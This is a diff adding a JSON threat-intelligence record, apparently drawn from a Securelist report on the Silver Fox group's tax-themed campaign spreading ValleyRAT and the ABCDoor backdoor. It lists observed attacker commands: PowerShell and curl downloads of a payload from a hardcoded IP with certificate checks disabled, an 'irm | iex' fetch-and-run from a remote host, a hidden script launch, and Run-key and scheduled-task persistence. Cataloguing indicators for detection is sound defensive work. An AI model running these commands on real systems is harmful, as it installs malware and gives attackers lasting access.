@@ -1,0 +1,97 @@
+{
+ "id": "2026-04-30-securelist-silver-fox-uses-the-new-abcdoor-backdoor-to-target-organizations",
+ "source": "securelist",
+ "sourceName": "Kaspersky Securelist",
+ "title": "Silver Fox uses the new ABCDoor backdoor to target organizations in Russia and India",
+ "url": "https://securelist.com/tr/silver-fox-tax-notification-campaign/120038/",
+ "published": "2026-04-30",
+ "summary": "The Silver Fox group is targeting companies in Russia and India by impersonating tax authorities to distribute ValleyRAT and the new ABCDoor backdoor.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -Command \"& {[System.Net.ServicePointManager]::SecurityProtocol = [System.Net.SecurityProtocolType]::Tls12; [System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}; $ProgressPreference = 'SilentlyContinue'; try { Invoke-WebRequest -Uri 'http://154.82.81.205/YD20251001143052.zip' -OutFile '$appdata\\appclient\\111.zip' -UseBasicParsing -TimeoutSec 600 } catch { exit 1 } }\"",
+   "program": "powershell.exe",
+   "section": "Custom ValleyRAT modules"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl.exe -L -o \"%LOCALAPPDATA%\\appclient\\111.zip\" \"http://154.82.81.205/YD20251001143052.zip\" --silent --show-error --insecure --max-time 600",
+   "program": "curl.exe",
+   "section": "Custom ValleyRAT modules"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c \"C:\\Users\\<user>\\AppData\\Local\\appclient\\update.bat\"",
+   "program": "cmd.exe",
+   "section": "Custom ValleyRAT modules"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Users\\<username>\\AppData\\Local\\appclient\\python\\pythonw.exe\" -m appclient",
+   "program": "pythonw.exe",
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c \"reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"AppClient\" /t REG_SZ /d \"\\\"<path_to_pythonw.exe>\\\" -m appclient\" /f\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c \"schtasks /create /sc minute /mo 1 /tn \"AppClient\" /tr \"<path_to_pythonw.exe> -m appclient\" /f\"",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%LOCALAPPDATA%\\applogs\\exception_logs.zip",
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%TEMP%\\tmpXXXXXXXX\\update.zip",
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -Command \"Start-Sleep -Seconds 5; Start-Process -FilePath \\\"%TEMP%\\tmpXXXXXXXX\\update\\update.ps1\\\" -ArgumentList \\\"%LOCALAPPDATA%\\appclient\\\" -WindowStyle Hidden\"",
+   "program": "powershell.exe",
+   "section": "ABCDoor Python backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -Command \"irm https://abc.fetish-friends.com/setup/install | iex\"",
+   "program": "powershell.exe",
+   "section": "Evolution of ABCDoor distribution methods"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c start /min python/pythonw.exe -m appclient",
+   "program": "cmd.exe",
+   "section": "Evolution of ABCDoor distribution methods"
+  }
+ ]
+}
